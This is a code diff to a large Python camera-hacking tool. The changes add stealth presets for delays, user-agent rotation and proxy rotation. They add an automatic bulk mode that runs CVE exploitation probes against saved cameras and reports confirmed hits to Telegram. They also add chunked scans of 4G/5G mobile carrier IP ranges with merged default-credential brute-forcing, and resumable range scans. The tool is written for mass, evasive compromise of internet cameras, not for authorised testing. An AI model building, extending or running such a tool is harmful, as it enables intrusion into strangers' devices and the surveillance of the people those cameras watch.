+                pname, mn, mx, _ = _STEALTH_PRESETS[choice]
+                if choice == '4':   # Custom
+                    _mn = float(input(f"  {G}Min delay (s) [{_STEALTH_MIN}]: {W}").strip() or _STEALTH_MIN)
+                    _mx = float(input(f"  {G}Max delay (s) [{_STEALTH_MAX}]: {W}").strip() or _STEALTH_MAX)
+                    _STEALTH_MIN = max(0.0, _mn)
+                    _STEALTH_MAX = max(_STEALTH_MIN, _mx)
+                    _STEALTH_PRESET_NAME = 'Custom'
+                else:
+                    _STEALTH_MIN, _STEALTH_MAX = mn, mx
+                    _STEALTH_PRESET_NAME = pname
+            else:
+                _STEALTH_MIN, _STEALTH_MAX = 0.20, 0.60
+                _STEALTH_PRESET_NAME = 'Medium'
         except Exception:
-            pass
-        print(f"  Delays: {_STEALTH_MIN:.2f}s – {_STEALTH_MAX:.2f}s")
+            _STEALTH_MIN, _STEALTH_MAX = 0.20, 0.60
+            _STEALTH_PRESET_NAME = 'Medium'
+        print(f"\n  {G}[✓] Stealth ON — {_STEALTH_PRESET_NAME} preset{W}  "
+              f"delays {_STEALTH_MIN:.2f}s – {_STEALTH_MAX:.2f}s  "
+              f"| UA rotation ON | proxy rotation ON")
     else:
-        print(f"\n{Y}[✓] Stealth Mode OFF{W} — normal speed resumed.")
+        print(f"\n{Y}[✓] Stealth Mode OFF{W} — settings kept, delays inactive.")
+    # ── Persist the new state so next run picks it up automatically ───────────
+    save_stealth_config()
+    print(f"  Saved to stealth_config.json ✓")
 
 
 # ── Tools Sub-menu Helpers ─────────────────────────────────────────────────────
@@ -16259,25 +16866,67 @@ def tools_submenu() -> None:
         # ── 10. CVE Lookup + Exploitation ─────────────────────────────────────
         elif sub == '10':
             try:
-                print(f"  {Y}(type 'b' to go back){W}")
-                _ct = input(f"{G}Camera type / model (e.g. hikvision, dahua): {W}").strip()
-                if _ct.lower() in ('b', 'back', ''):
+                print(f"\n{C}CVE Lookup Mode:{W}")
+                print(f"  {Y}1.{W} Lookup by camera type (manual)")
+                print(f"  {Y}2.{W} Bulk scan from saved ValidCamera files")
+                print(f"  {Y}b.{W} Back")
+                _cve_mode = input(f"{G}Choice: {W}").strip().lower()
+                if _cve_mode in ('b', 'back', ''):
                     continue
-                cves = check_cve(_ct)
-                if cves:
-                    print(f"\n{C}CVE findings for '{_ct}':{W}")
-                    for _cve, _desc, _sev in cves:
-                        _sc = R if _sev == 'CRITICAL' else Y if _sev == 'HIGH' else W
-                        print(f"  {_sc}[{_sev}]{W} {C}{_cve}{W} — {_desc}")
-                    # ── Offer to run live exploitation PoC ────────────────────
-                    try:
-                        _do_exp = input(
-                            f"\n{Y}Try exploitation PoC HTTP requests? (requires IP:PORT) [Y/n]: {W}"
-                        ).strip().lower()
-                        if _do_exp != 'n':
-                            _exp_target = input(f"{G}Target IP:PORT (e.g. 192.168.1.100:80): {W}").strip()
-                            if _exp_target and _exp_target.lower() not in ('b', 'back'):
-                                _exp_ip, _, _exp_pt = _exp_target.partition(':')
+
+                if _cve_mode == '2':
+                    # ── Bulk mode: load from ValidCamera files ─────────────
+                    _cve_cams = _pick_cameras_bulk('CVE Lookup')
+                    if not _cve_cams:
+                        continue
+                    print(f"\n{C}[→] Running CVE lookup on {len(_cve_cams)} cameras...{W}")
+                    _cve_all_hits = []
+                    for _cam10 in _cve_cams:
+                        _ct10  = _cam10.get('camera_type', '')
+                        _ip10  = _cam10.get('ip', '')
+                        _pt10  = _cam10.get('port', 80)
+                        _cves10 = check_cve(_ct10)
+                        if _cves10:
+                            print(f"\n{Y}[{_ip10}:{_pt10}]{W} {_ct10}")
+                            for _cve, _desc, _sev in _cves10:
+                                _sc = R if _sev == 'CRITICAL' else Y if _sev == 'HIGH' else W
+                                print(f"  {_sc}[{_sev}]{W} {C}{_cve}{W} — {_desc}")
+                            # Auto-run PoC
+                            _exp_r = try_exploit_cve(_ip10, int(_pt10), _ct10)
+                            _hits10 = [r for r in _exp_r if r.get('exploited')]
+                            _cve_all_hits.extend(_hits10)
+                            if _hits10 and TELEGRAM_CONFIG.get("enabled"):
+                                _tg10 = (f"🚨 <b>CVE Exploitation Confirmed!</b>\n"
+                                         f"📍 <code>{_ip10}:{_pt10}</code>\n"
+                                         f"📷 Type: {_ct10}\n\n")
+                                for _er10 in _hits10:
+                                    _tg10 += (f"🔓 <b>{_er10['cve_id']}</b> [{_er10['severity']}]\n"
+                                              f"   {_er10['desc']}\n"
+                                              f"   HTTP {_er10['status_code']}\n\n")
+                                send_telegram_message(_tg10)
+                        else:
+                            print(f"  {Y}[{_ip10}] No known CVEs for '{_ct10}'{W}")
+                    print(f"\n{G}[✓] Bulk CVE scan done. {len(_cve_all_hits)} confirmed vulnerable.{W}")
+
+                else:
+                    # ── Manual mode ───────────────────────────────────────
+                    print(f"  {Y}(type 'b' to go back){W}")
+                    _ct = input(f"{G}Camera type / model (e.g. hikvision, dahua): {W}").strip()
+                    if _ct.lower() in ('b', 'back', ''):
+                        continue
+                    cves = check_cve(_ct)
+                    if cves:
+                        print(f"\n{C}CVE findings for '{_ct}':{W}")
+                        for _cve, _desc, _sev in cves:
+                            _sc = R if _sev == 'CRITICAL' else Y if _sev == 'HIGH' else W
+                            print(f"  {_sc}[{_sev}]{W} {C}{_cve}{W} — {_desc}")
+                        # ── Offer to run live exploitation PoC ────────────
+                        try:
+                            _do_exp = input(
+                                f"\n{Y}Try exploitation PoC? Enter IP:PORT or press Enter to skip: {W}"
+                            ).strip().lower()
+                            if _do_exp and _do_exp not in ('n', 'b', 'back'):
+                                _exp_ip, _, _exp_pt = _do_exp.partition(':')
                                 _exp_port = int(_exp_pt or 80)
                                 print(f"\n{C}[→] Running CVE exploitation probes on {_exp_ip}:{_exp_port}...{W}")
                                 _exp_results = try_exploit_cve(_exp_ip, _exp_port, _ct)
@@ -16297,10 +16946,10 @@ def tools_submenu() -> None:
                                         send_telegram_message(_tg_cve10)
                                 else:
                                     print(f"{Y}  No confirmed vulnerabilities from PoC requests.{W}")
-                    except (EOFError, KeyboardInterrupt, ValueError):
-                        pass
-                else:
-                    print(f"{Y}  No known CVEs for '{_ct}'.{W}")
+                        except (EOFError, KeyboardInterrupt, ValueError):
+                            pass
+                    else:
+                        print(f"{Y}  No known CVEs for '{_ct}'.{W}")
             except (EOFError, KeyboardInterrupt):
                 pass
             if _tools_wait_back():
@@ -16326,24 +16975,27 @@ def tools_submenu() -> None:
 
         # ── 14. Scan Mascot Demo ───────────────────────────────────────────────
         elif sub == '14':
-            for ev in ('idle', 'scanning', 'found', 'empty', 'error'):
-                mascot_react(ev, f"Event: {ev}")
-                time.sleep(0.5)
+            run_mascot_demo()
             if _tools_wait_back():
                 continue
 
         # ── 15. Config Backup Analyzer ────────────────────────────────────────
         elif sub == '15':
             try:
+                # Only real camera config backups — exclude scan progress JSON files
                 _files = [f for f in os.listdir(SCRIPT_DIR)
                           if f.endswith(('.bin', '.cfg', '.backup', '.bak', '.dat'))
+                          and not f.endswith('.json.bak')
+                          and not f.startswith(('scan_progress', 'brute_progress'))
                           and os.path.isfile(os.path.join(SCRIPT_DIR, f))]
                 _dcdir = os.path.join(SCRIPT_DIR, 'DeviceConfigs')
                 if os.path.isdir(_dcdir):
-                    _files += [os.path.join(_dcdir, f) for f in os.listdir(_dcdir)]
+                    _files += [os.path.join(_dcdir, f) for f in os.listdir(_dcdir)
+                               if not f.endswith('.json.bak')]
                 if not _files:
-                    print(f"{Y}[!] No config backup files found. "
-                          f"Use option 4 to download one first.{W}")
+                    print(f"{Y}[!] No camera config backup files found.{W}")
+                    print(f"  {C}→ Use Extra Tools → 4 (Config File Downloader) to fetch one from a camera.{W}")
+                    print(f"  {C}→ Scan progress files (brute_progress.json.bak etc.) are not camera configs.{W}")
                 else:
                     print(f"\n{C}Config backup files:{W}")
                     for _i, _fp in enumerate(_files, 1):
@@ -16550,34 +17202,121 @@ def tools_submenu() -> None:
         # ── 23. 4G/5G Modem Camera Target Ranges ─────────────────────────────
         elif sub == '23':
             try:
+                import ipaddress as _ip23mod
                 print(f"  {Y}(blank=all countries, 'b'=back){W}")
                 _cc23 = input(f"{G}Country code: {W}").strip().upper()
                 if _cc23 == 'B':
                     continue
                 _ranges23 = list_mobile_camera_targets(_cc23)
                 if _ranges23:
-                    print(f"\n  {G}s.{W} Scan one of the ranges above")
+                    # Re-print numbered list for selection
+                    print()
+                    for _idx23, (_tcc23, _cidr23) in enumerate(_ranges23, 1):
+                        print(f"  {Y}{_idx23:>3}.{W} {_tcc23}  {_cidr23}")
+                    print(f"\n  {G}a.{W} Scan ALL ranges above sequentially")
+                    print(f"  {G}s.{W} Scan one specific range")
                     print(f"  {G}b.{W} Back to menu")
                     try:
-                        _act23 = input(f"{G}Action (s/b): {W}").strip().lower()
-                        if _act23 == 's':
-                            for _idx23, (_tcc23, _cidr23) in enumerate(_ranges23, 1):
-                                print(f"  {Y}{_idx23:>3}.{W} {_tcc23} {_cidr23}")
-                            _cidx23 = input(f"{G}Select range number: {W}").strip()
+                        _act23 = input(f"{G}Action (a/s/b): {W}").strip().lower()
+
+                        # ── Dedicated 4G/5G output file ───────────────────────
+                        _4g_cc_label = _cc23 if _cc23 else 'ALL'
+                        _4g_out_file = os.path.join(
+                            SCRIPT_DIR,
+                            f"{_4g_cc_label}_4G5G_ValidCamera.txt"
+                        )
+                        global cctv_output_file
+                        _prev_output = cctv_output_file
+                        cctv_output_file = _4g_out_file
+                        print(f"{C}[4G/5G] Results → {os.path.basename(_4g_out_file)}{W}")
+
+                        # ── Temporarily use 4G-specific port list ─────────────────
+                        _prev_ports23 = list(_cli_port_override)
+                        _cli_port_override.clear()
+                        _cli_port_override.extend(_4G_PORTS)
+
+                        if _act23 == 'a':
+                            # ── Scan ALL ranges one by one, chunked ────────────────────
+                            _creds23 = _merge_4g_creds(load_credentials())
+                            for _ridx23, (_tcc23, _cidr23) in enumerate(_ranges23, 1):
+                                if _stop_requested.is_set():
+                                    break
+                                try:
+                                    _net23     = _ip23mod.IPv4Network(_cidr23, strict=False)
+                                    _nhosts23  = _net23.num_addresses - 2
+                                    _chunks23  = _cidr_to_chunks(_cidr23)
+                                    if not _chunks23:
+                                        continue
+                                    _ctot23 = _chunks23[0][3]
+                                    print(f"\n{C}[4G/5G Scan {_ridx23}/{len(_ranges23)}] "
+                                          f"{_tcc23} {_cidr23} — {_nhosts23:,} IPs"
+                                          + (f" ({_ctot23} blocks)" if _ctot23 > 1 else "")
+                                          + f"{W}")
+                                    for _cs23, _ce23, _cnum23, _ in _chunks23:
+                                        if _stop_requested.is_set():
+                                            break
+                                        if _ctot23 > 1:
+                                            print(f"{C}  ↳ Block {_cnum23}/{_ctot23}: "
+                                                  f"{_cs23} – {_ce23}{W}")
+                                        scan_ip_range(_cs23, _ce23, _creds23)
+                                except Exception as _e23err:
+                                    print(f"{R}[!] Skipped {_cidr23}: {_e23err}{W}")
+                            print(f"\n{G}[✓] All {len(_ranges23)} 4G/5G ranges scanned.{W}")
+                            print(f"{G}[✓] Results saved → {_4g_out_file}{W}")
+
+                        elif _act23 == 's':
+                            print(f"  {Y}Enter a number (e.g. 4), a range (e.g. 4-11), or comma list (e.g. 1,3,5){W}")
+                            _cidx23 = input(f"{G}Select range(s): {W}").strip()
                             try:
-                                import ipaddress as _ip23mod
-                                _sel23 = _ranges23[int(_cidx23) - 1][1]
-                                _net23 = _ip23mod.IPv4Network(_sel23, strict=False)
-                                _hs23  = list(_net23.hosts())
-                                if _hs23:
-                                    _s23 = str(_hs23[0])
-                                    _e23 = str(_hs23[-1])
-                                    print(f"{C}[4G/5G Scan] {_sel23} → {_s23} – {_e23}{W}")
-                                    scan_ip_range(_s23, _e23, load_credentials())
+                                # Parse single / range / comma list
+                                _sel_indices23 = []
+                                for _part23 in _cidx23.split(','):
+                                    _part23 = _part23.strip()
+                                    if '-' in _part23:
+                                        _lo23, _hi23 = _part23.split('-', 1)
+                                        _sel_indices23.extend(range(int(_lo23) - 1, int(_hi23)))
+                                    else:
+                                        _sel_indices23.append(int(_part23) - 1)
+                                _creds23s = _merge_4g_creds(load_credentials())
+                                for _si23 in _sel_indices23:
+                                    if _stop_requested.is_set():
+                                        break
+                                    if _si23 < 0 or _si23 >= len(_ranges23):
+                                        print(f"{R}[!] Range {_si23+1} out of bounds, skipped.{W}")
+                                        continue
+                                    _tcc23s, _sel23 = _ranges23[_si23]
+                                    _net23s    = _ip23mod.IPv4Network(_sel23, strict=False)
+                                    _nhosts23s = _net23s.num_addresses - 2
+                                    _chunks23s = _cidr_to_chunks(_sel23)
+                                    if _chunks23s:
+                                        _ctot23s = _chunks23s[0][3]
+                                        print(f"{C}[4G/5G Scan {_si23+1}] {_tcc23s} {_sel23} "
+                                              f"— {_nhosts23s:,} IPs"
+                                              + (f" ({_ctot23s} blocks)" if _ctot23s > 1 else "")
+                                              + f"{W}")
+                                        for _cs23s, _ce23s, _cnum23s, _ in _chunks23s:
+                                            if _stop_requested.is_set():
+                                                break
+                                            if _ctot23s > 1:
+                                                print(f"{C}  ↳ Block {_cnum23s}/{_ctot23s}: "
+                                                      f"{_cs23s} – {_ce23s}{W}")
+                                            scan_ip_range(_cs23s, _ce23s, _creds23s)
+                                print(f"{G}[✓] Results saved → {_4g_out_file}{W}")
                             except (IndexError, ValueError) as _e23err:
                                 print(f"{R}[!] Error: {_e23err}{W}")
+
+                        # ── Restore ports and output file ─────────────────────
+                        _cli_port_override.clear()
+                        _cli_port_override.extend(_prev_ports23)
+                        cctv_output_file = _prev_output
                     except (EOFError, KeyboardInterrupt):
-                        pass
+                        # Make sure ports/output are always restored on abort
+                        try:
+                            _cli_port_override.clear()
+                            _cli_port_override.extend(_prev_ports23)
+                            cctv_output_file = _prev_output
+                        except Exception:
+                            pass
             except (EOFError, KeyboardInterrupt):
                 pass
             if _tools_wait_back():
@@ -16606,9 +17345,8 @@ def tools_submenu() -> None:
 
         # ── 26. Random Cyber Fact ──────────────────────────────────────────────
         elif sub == '26':
-            show_random_fact()
-            if _tools_wait_back():
-                continue
+            show_random_fact(count=3)
+            continue
 
         # ── 27. Scan Mood Indicator ────────────────────────────────────────────
         elif sub == '27':
@@ -16983,6 +17721,7 @@ def main():
     _start_mem_monitor()
     load_proxies()
     load_geo_api_keys_from_config()
+    load_stealth_config()                 # restore stealth preset saved from last session
     load_stealth_config_from_telegram()
     show_random_fact()
 
@@ -27053,8 +27792,15 @@ if (CAMERAS.length > 0) {{
                          help='Auto-enable parallel login check (Option 2) with N concurrent '
                               'files — skips the interactive prompt; useful for headless / '
                               'scheduled runs.  N must be 1-8.  Example: --parallel-brute 3')
+    _parser.add_argument('--tg-fail-threshold', metavar='N', type=int, default=5,
+                         help='Telegram pool-health watchdog: force a session reset after N '
+                              'consecutive send-failures (default: 5, range: 1-50). '
+                              'Lower = faster recovery; higher = fewer resets on flaky networks.')
     # Parse only known args so nothing breaks if extra args are passed
     _args, _ = _parser.parse_known_args()
+    # Expose parsed args globally so other modules (e.g. Telegram worker) can read them
+    global _CLI_ARGS
+    _CLI_ARGS = _args
 
     # ── Apply --admin-account override ───────────────────────────────────────
     global _ADMIN_ACCOUNT_NAME
@@ -27405,16 +28151,49 @@ if (CAMERAS.length > 0) {{
 
             if _do_scan and _startup_scan_prog:
                 _rc = _startup_scan_prog.get('country_code', '')
-                _resume_country = next(
-                    (c for c in COUNTRIES.values() if c.get('code') == _rc), None
-                )
-                if _resume_country:
-                    print(f"\n{Fore.GREEN}[✓] Resuming IP scan for "
-                          f"{_resume_country['name']} ({_rc})...{Style.RESET_ALL}\n")
-                    scan_country_cameras_detection_only(_resume_country)
+                # ── Detect IP-range format (e.g. "202.69.128.1-202.69.191.254") ──
+                # scan_ip_range() stores "start-end" as country_code; it is NOT a
+                # real country code so COUNTRIES.values() will never match it.
+                _rc_is_ip_range = ('.' in _rc and '-' in _rc)
+                if _rc_is_ip_range:
+                    # Parse "start_ip-end_ip" back out
+                    try:
+                        _rip_parts = _rc.rsplit('-', 1)
+                        # Handle IPv4 addresses which contain dots but not dashes
+                        # Format is always "A.B.C.D-W.X.Y.Z"
+                        _ip_dash = _rc.rfind('-')
+                        _rip_start = _rc[:_ip_dash]
+                        _rip_end   = _rc[_ip_dash+1:]
+                        _rip_done  = _startup_scan_prog.get('scanned_count', 0)
+                        _rip_total = _startup_scan_prog.get('total_ips', 0)
+                        _rip_last  = _startup_scan_prog.get('last_ip_in_range', '')
+                        _rip_pct   = int(_rip_done * 100 / _rip_total) if _rip_total else 0
+                        print(f"\n{Fore.CYAN}[✓] Resuming IP range scan:{Style.RESET_ALL}")
+                        print(f"    Range : {_rip_start} – {_rip_end}")
+                        print(f"    Done  : {_rip_done:,}/{_rip_total:,} IPs ({_rip_pct}%)")
+                        if _rip_last:
+                            print(f"    Last  : {_rip_last}")
+                        print(f"\n{Fore.YELLOW}  Note: IP-range scans restart from the beginning")
+                        print(f"  (already-found cameras in the output file are skipped).{Style.RESET_ALL}\n")
+                        clear_scan_progress()
+                        _rip_creds = _merge_4g_creds(load_credentials())
+                        # Use chunked scanning for large CIDRs via start-end range
+                        scan_ip_range(_rip_start, _rip_end, _rip_creds)
+                    except Exception as _rip_err:
+                        print(f"{Fore.YELLOW}[!] Could not parse IP range '{_rc}': {_rip_err}. "
+                              f"Clearing saved progress.{Style.RESET_ALL}")
+                        clear_scan_progress()
                 else:
-                    print(f"{Fore.YELLOW}[!] Country '{_rc}' not found. Clearing saved progress.{Style.RESET_ALL}")
-                    clear_scan_progress()
+                    _resume_country = next(
+                        (c for c in COUNTRIES.values() if c.get('code') == _rc), None
+                    )
+                    if _resume_country:
+                        print(f"\n{Fore.GREEN}[✓] Resuming IP scan for "
+                              f"{_resume_country['name']} ({_rc})...{Style.RESET_ALL}\n")
+                        scan_country_cameras_detection_only(_resume_country)
+                    else:
+                        print(f"{Fore.YELLOW}[!] Country '{_rc}' not found. Clearing saved progress.{Style.RESET_ALL}")
+                        clear_scan_progress()
 
             elif _do_brute and _startup_brute_prog:
                 _bf_path = _startup_brute_prog.get('input_file', '')
